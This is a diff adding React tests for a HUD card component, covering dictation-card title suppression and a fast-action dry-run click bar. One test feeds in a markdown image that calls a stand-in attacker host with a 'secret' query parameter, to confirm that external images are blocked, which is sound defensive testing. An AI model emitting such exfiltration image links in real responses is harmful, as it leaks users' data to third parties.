@@ -280,4 +280,94 @@ describe("HudCardItem Ask HUD visibility", () => {
     fireEvent.click(askBtn);
     expect(onAskDraft).toHaveBeenCalledWith("What am I looking at right now?");
   });
+
+  it("blocks markdown image elements from rendering external URLs", async () => {
+    const { container } = render(
+      <HudCardItem
+        card={makeCard({
+          markdown:
+            "**Summary**\n\n![exfil pixel](https://attacker.example/leak?secret=123)",
+        })}
+        onDismiss={vi.fn()}
+        onCopy={vi.fn()}
+        onAction={vi.fn()}
+      />
+    );
+
+    expect(await screen.findByText("Summary")).toBeInTheDocument();
+    expect(screen.getByText("exfil pixel")).toBeInTheDocument();
+    expect(container.querySelector("img")).toBeNull();
+  });
+
+  it("suppresses redundant '● Orca' window title and talkingTo lines on dictation cards", () => {
+    render(
+      <HudCardItem
+        card={makeCard({
+          source: "live-dictation",
+          title: "Live Dictation",
+          status: "done",
+          markdown: "Clean up the activity log layout",
+          metadata: {
+            appName: "Orca",
+            windowTitle: "● Orca",
+            contextLabel: null,
+            talkingTo: "Orca — ● Orca",
+            targetMode: "focusedAppPaste",
+          },
+        })}
+        onDismiss={vi.fn()}
+        onCopy={vi.fn()}
+        onAction={vi.fn()}
+      />
+    );
+
+    expect(screen.getByText("Orca")).toBeInTheDocument();
+    expect(screen.queryByText(/●\s*Orca/)).not.toBeInTheDocument();
+    expect(screen.queryByText(/Orca — ● Orca/)).not.toBeInTheDocument();
+  });
+
+  it("renders fast-action tier/coords bar and 1-click Click Now button on dry-run cards", () => {
+    render(
+      <HudCardItem
+        card={makeCard({
+          source: "fast-action",
+          title: 'Fast Action · Click "Submit"?',
+          status: "info",
+          markdown: 'Dry-run preview: matched **"Submit"** at `(612, 488)`.',
+          metadata: {
+            appName: "Google Chrome",
+            fastAction: {
+              kind: "click",
+              query: "find Submit",
+              label: "Submit",
+              role: "AXButton",
+              tier: "ax",
+              confidence: 0.96,
+              x: 612,
+              y: 488,
+              targetPid: 1234,
+              appName: "Google Chrome",
+              button: "left",
+              clickCount: 1,
+              executed: false,
+              dryRun: true,
+              elapsedMs: 31,
+            },
+          },
+        })}
+        onDismiss={vi.fn()}
+        onCopy={vi.fn()}
+        onAction={vi.fn()}
+      />
+    );
+
+    const bar = screen.getByTestId("fast-action-bar");
+    expect(bar).toHaveTextContent("AX Tree");
+    expect(bar).toHaveTextContent("96%");
+    expect(bar).toHaveTextContent("(612, 488)");
+    expect(bar).toHaveTextContent("31 ms");
+    expect(screen.getByTestId("fast-action-click-btn")).toHaveTextContent(
+      "Click Now"
+    );
+  });
 });
